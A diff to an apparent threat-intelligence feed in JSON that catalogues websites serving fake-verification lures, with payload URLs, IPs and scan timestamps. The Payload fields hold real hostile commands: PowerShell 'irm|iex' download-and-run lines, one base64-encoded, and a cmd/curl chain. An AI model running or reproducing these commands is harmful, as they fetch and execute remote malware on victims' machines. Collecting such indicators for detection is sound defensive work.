@@ -1,5 +1,37 @@
 [
   {
+    "UrlDomain": "4qbl.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/625d2a36bbf7c0d4"
+    ],
+    "IP": [
+      "50.6.160.33"
+    ],
+    "Related": [],
+    "Payload": "irm 'browser.older-codes.beer/625d2a36bbf7c0d4'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/625d2a36bbf7c0d4"
+    ],
+    "ReportId": "cmxprbopr00za0oml0xwsf1gp",
+    "ScannedAt": "2026-12-16T06:36:16.267000+00:00"
+  },
+  {
+    "UrlDomain": "culturens.ca",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "72.15.149.70"
+    ],
+    "Related": [],
+    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAGIAaQBvAGUAbgB2AGkAcgBvAG4AbQBlAG4AdABzAGUAcgB2AGkAYwBlAHMALgBjAG8AbQApAAoACgA=\";     Submit Request #385iLM",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxprb8x100yh0omloen4wsad",
+    "ScannedAt": "2026-12-16T06:35:55.794000+00:00"
+  },
+  {
     "UrlDomain": "bel-export.com",
     "DeliveryUrl": [
       "verify.bel-export.com",
@@ -14240,31 +14272,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxed1c1h055q0omll511xmk2",
     "ScannedAt": "2026-12-08T07:10:50.754000+00:00"
-  },
-  {
-    "UrlDomain": "evergreenhomes.in",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "103.211.216.53"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxecj0oq05270omlf0iwnv9x",
-    "ScannedAt": "2026-12-08T06:56:35.988000+00:00"
   }
 ]
